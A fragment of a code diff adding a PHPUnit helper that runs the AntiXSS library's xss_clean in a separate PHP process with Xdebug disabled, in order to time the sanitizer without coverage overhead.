+     * with "XDEBUG_MODE=coverage", above all Xdebug 2 on PHP 7.1) the loops of the filter in PHP code run many
+     * times slower, so a limit measured there says nothing about the code. The tests still clean the same input
+     * in this process too, so that coverage and mutation testing see that run.
+     *
+     * @param string $input
+     *
+     * @return array{duration: float, found: bool, output: string}
+     */
+    private function cleanInSeparateProcessWithoutCoverage($input)
+    {
+        $inputFile = (string) \tempnam(\sys_get_temp_dir(), 'anti_xss_input_');
+        $scriptFile = (string) \tempnam(\sys_get_temp_dir(), 'anti_xss_script_');
+        \file_put_contents($inputFile, $input);
+        \file_put_contents(
+            $scriptFile,
+            '<?php require ' . \var_export(\dirname(__DIR__) . '/vendor/autoload.php', true) . ';'
+            . '$input = (string) file_get_contents(' . \var_export($inputFile, true) . ');'
+            . '$antiXss = new \voku\helper\AntiXSS();'
+            . '$start = microtime(true);'
+            . '$output = $antiXss->xss_clean($input);'
+            . '$duration = microtime(true) - $start;'
+            . 'echo base64_encode(serialize(["duration" => $duration, "found" => $antiXss->isXssFound() === true, "output" => $output]));'
+        );
+
+        $output = [];
+        \exec(
+            'XDEBUG_MODE=off ' . \escapeshellarg(\PHP_BINARY)
+            . ' -d xdebug.coverage_enable=0 -d xdebug.default_enable=0 -d max_execution_time=0 '
+            . \escapeshellarg($scriptFile) . ' 2>&1',
+            $output,
+            $exitCode
+        );
+        \unlink($inputFile);
+        \unlink($scriptFile);
+
+        static::assertSame(0, $exitCode, \implode("\n", $output));
+        $result = \unserialize((string) \base64_decode((string) \end($output), true), ['allowed_classes' => false]);
+        if (!\is_array($result)) {
+            static::fail(\implode("\n", $output));
+        }
+
+        return $result;
     }
 }
